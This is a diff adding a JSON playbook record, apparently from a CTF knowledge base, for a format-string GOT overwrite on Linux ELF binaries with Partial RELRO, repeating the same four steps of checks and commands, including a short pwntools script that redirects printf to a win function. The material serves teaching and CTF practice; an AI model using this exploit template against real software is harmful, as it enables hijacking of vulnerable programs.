@@ -1,0 +1,402 @@
+{
+  "schema_version": "2.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [
+    "GOT hijack",
+    "fmtstr GOT overwrite",
+    "printf GOT"
+  ],
+  "related_techniques": [
+    "format-string",
+    "ret2libc"
+  ],
+  "required_evidence": [
+    {
+      "kind": "artifact",
+      "description": "checksec output showing Partial RELRO",
+      "required": true,
+      "source": ""
+    },
+    {
+      "kind": "artifact",
+      "description": "GOT address and target function address used in the write",
+      "required": true,
+      "source": ""
+    },
+    {
+      "kind": "artifact",
+      "description": "Output proving the hijacked call executed the target",
+      "required": true,
+      "source": ""
+    }
+  ],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [
+      "GOT slot overwritten",
+      "Hijacked function transfers control to win/system",
+      "Flag printed or shell obtained"
+    ],
+    "artifacts": [
+      "offset",
+      "GOT address",
+      "execution output"
+    ],
+    "confidence": "high"
+  },
+  "failure_modes": [
+    {
+      "symptom": "Program crashes after the write",
+      "likely_cause": "Wrong offset or partially written address",
+      "alternative": "Write byte-by-byte with %hhn and verify with a debugger",
+      "next_technique": "ret2libc"
+    }
+  ],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 15,
+    "max_minutes": 50,
+    "notes": "Format-string offset discovery is the main variable."
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [],
+  "id": "p6-format-string-got-overwrite",
+  "technique_id": "TECH-FC059051228852ED",
+  "name": "Format string GOT overwrite",
+  "category": "pwn",
+  "schema_category": "",
+  "subcategory": "got_overwrite",
+  "platform": "Linux ELF with Partial RELRO",
+  "difficulty": "medium",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "ELF",
+    "GOT/PLT",
+    "format string",
+    "pwntools"
+  ],
+  "description": "Overwrite a GOT entry with the address of a win function or system so the next call to the hijacked function executes attacker-chosen code. Reached through a format-string arbitrary write or a stack overflow when the binary has Partial RELRO.",
+  "concept": "With Partial RELRO the GOT is writable; redirecting a frequently called import turns a write primitive into control flow.",
+  "objective": "Hijack execution by overwriting a GOT slot with a target function address.",
+  "prerequisites": [],
+  "indicators": [
+    "checksec shows Partial RELRO",
+    "Format string with a controllable argument index",
+    "A win() function or system/one_gadget available",
+    "objdump -R lists writable GOT entries"
+  ],
+  "flag_method": {
+    "method": "win() prints the flag or system('/bin/sh') reads it.",
+    "location": "Printed by the target function or on disk.",
+    "format": "PREFIX{placeholder}"
+  },
+  "lessons_learned": [
+    "Partial RELRO is the precondition; Full RELRO removes this path.",
+    "Pick a GOT entry that is called after the write.",
+    "Null bytes in 64-bit addresses require two-stage writes."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "ELF",
+    "url": "https://ir0nstone.gitbook.io/notes/types/stack/format-string",
+    "author": "ir0nstone",
+    "license": "see source",
+    "retrieved_at": "2026-11-30T00:00:00+00:00",
+    "content_sha256": "3dbe90e397613de54b603931f135d991c38736e2195432bde0b08154d64bb7c5",
+    "usage_note": "Curated gap-fill; source terms: see source.",
+    "source_urls": [
+      "https://ir0nstone.gitbook.io/notes/types/stack/format-string"
+    ]
+  },
+  "source_urls": [
+    "https://ir0nstone.gitbook.io/notes/types/stack/format-string"
+  ],
+  "source_repository": "local",
+  "author": "ir0nstone",
+  "license": "see source",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Derived from challenge write-ups in the local corpus; method was not independently re-executed.",
+    "evidence": "Corpus prevalence and command patterns extracted from indexed challenge records.",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-12-02T07:34:30.600415+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Enriched from local challenge-corpus evidence with required checks and timing; procedure was not independently executed. Curated from public documentation/research; not executed. https://ir0nstone.gitbook.io/notes/types/stack/format-string",
+  "when": {
+    "signals": [
+      "Partial RELRO",
+      "format string or arbitrary write",
+      "win function present"
+    ],
+    "services": [],
+    "os": "linux",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "relro",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Check RELRO and GOT writability",
+      "action": "Confirm Partial RELRO and list relocation entries.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "checksec --file=./vuln; objdump -R ./vuln | grep -E 'printf|puts|exit|free'",
+      "commands": [
+        {
+          "shell": "checksec --file=./vuln; objdump -R ./vuln | grep -E 'printf|puts|exit|free'",
+          "description": "",
+          "expected": "Partial RELRO and writable GOT addresses."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Partial RELRO and writable GOT addresses.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Full RELRO: target __free_hook/__malloc_hook or a stack return address instead.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "primitive",
+      "order": 2,
+      "phase": "analysis",
+      "title": "Find the write primitive",
+      "action": "Determine the format-string offset or overflow offset that reaches the target address.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "pwn cyclic 200 | ./vuln; ./vuln <<< '%p.%p.%p.%p.%p.%p'",
+      "commands": [
+        {
+          "shell": "pwn cyclic 200 | ./vuln; ./vuln <<< '%p.%p.%p.%p.%p.%p'",
+          "description": "",
+          "expected": "Argument index or offset under attacker control."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Argument index or offset under attacker control.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use fmtstr_payload to automate the offset calculation.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "payload",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Write the target address into the GOT",
+      "action": "Use fmtstr_payload or a ROP write to place win/system into the hijacked slot.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "",
+      "commands": [],
+      "code": "from pwn import *\nelf = context.binary = ELF('./vuln')\np = process()\npayload = fmtstr_payload(6, {elf.got['printf']: elf.sym['win']})\np.sendline(payload)\np.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "Next printf call jumps to win and prints the flag.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If the address contains null bytes, write it in two halves with %hn.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "trigger",
+      "order": 4,
+      "phase": "exploitation",
+      "title": "Trigger the hijacked call",
+      "action": "Send input that causes the program to call the overwritten function.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "printf 'trigger\\n' | ./vuln",
+      "commands": [
+        {
+          "shell": "printf 'trigger\\n' | ./vuln",
+          "description": "",
+          "expected": "win/system executes and the flag is printed or a shell spawns."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "win/system executes and the flag is printed or a shell spawns.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Choose a GOT entry that is called after the write (printf, puts, exit).",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "relro",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Check RELRO and GOT writability",
+      "action": "Confirm Partial RELRO and list relocation entries.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "checksec --file=./vuln; objdump -R ./vuln | grep -E 'printf|puts|exit|free'",
+      "commands": [
+        {
+          "shell": "checksec --file=./vuln; objdump -R ./vuln | grep -E 'printf|puts|exit|free'",
+          "description": "",
+          "expected": "Partial RELRO and writable GOT addresses."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Partial RELRO and writable GOT addresses.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Full RELRO: target __free_hook/__malloc_hook or a stack return address instead.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "primitive",
+      "order": 2,
+      "phase": "analysis",
+      "title": "Find the write primitive",
+      "action": "Determine the format-string offset or overflow offset that reaches the target address.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "pwn cyclic 200 | ./vuln; ./vuln <<< '%p.%p.%p.%p.%p.%p'",
+      "commands": [
+        {
+          "shell": "pwn cyclic 200 | ./vuln; ./vuln <<< '%p.%p.%p.%p.%p.%p'",
+          "description": "",
+          "expected": "Argument index or offset under attacker control."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Argument index or offset under attacker control.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use fmtstr_payload to automate the offset calculation.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "payload",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Write the target address into the GOT",
+      "action": "Use fmtstr_payload or a ROP write to place win/system into the hijacked slot.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "",
+      "commands": [],
+      "code": "from pwn import *\nelf = context.binary = ELF('./vuln')\np = process()\npayload = fmtstr_payload(6, {elf.got['printf']: elf.sym['win']})\np.sendline(payload)\np.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "Next printf call jumps to win and prints the flag.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If the address contains null bytes, write it in two halves with %hn.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "trigger",
+      "order": 4,
+      "phase": "exploitation",
+      "title": "Trigger the hijacked call",
+      "action": "Send input that causes the program to call the overwritten function.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "printf 'trigger\\n' | ./vuln",
+      "commands": [
+        {
+          "shell": "printf 'trigger\\n' | ./vuln",
+          "description": "",
+          "expected": "win/system executes and the flag is printed or a shell spawns."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "win/system executes and the flag is printed or a shell spawns.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Choose a GOT entry that is called after the write (printf, puts, exit).",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "checksec",
+    "objdump",
+    "pwntools",
+    "one_gadget"
+  ],
+  "playbook_type": "technique",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-29T13:36:17.232083+00:00",
+  "updated_at": "2026-12-02T07:38:31.036594+00:00"
+}
